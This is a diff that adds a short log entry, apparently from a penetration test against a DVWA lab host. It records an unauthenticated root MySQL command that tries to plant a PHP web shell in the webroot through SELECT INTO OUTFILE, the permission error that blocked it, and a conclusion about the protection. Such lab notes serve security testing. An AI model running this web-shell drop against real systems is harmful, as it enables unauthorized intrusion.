@@ -1,0 +1,10 @@
+# MySQL OUTFILE attempt (2026-03-04 06:20)
+Command:
+```
+mysql -h 192.168.100.227 -uroot --skip-ssl -e "SELECT '<?php system(\\'id\\'); ?>' INTO OUTFILE '/var/www/dvwa/hax.php';"
+```
+Result:
+```
+ERROR 1 (HY000) at line 1: Can't create/write to file '/var/www/dvwa/hax.php' (Errcode: 13)
+```
+Conclusion: although MySQL allows unauthenticated access, the webroot is protected by filesystem permissions, blocking direct web-shell drops via `SELECT ... INTO OUTFILE`.
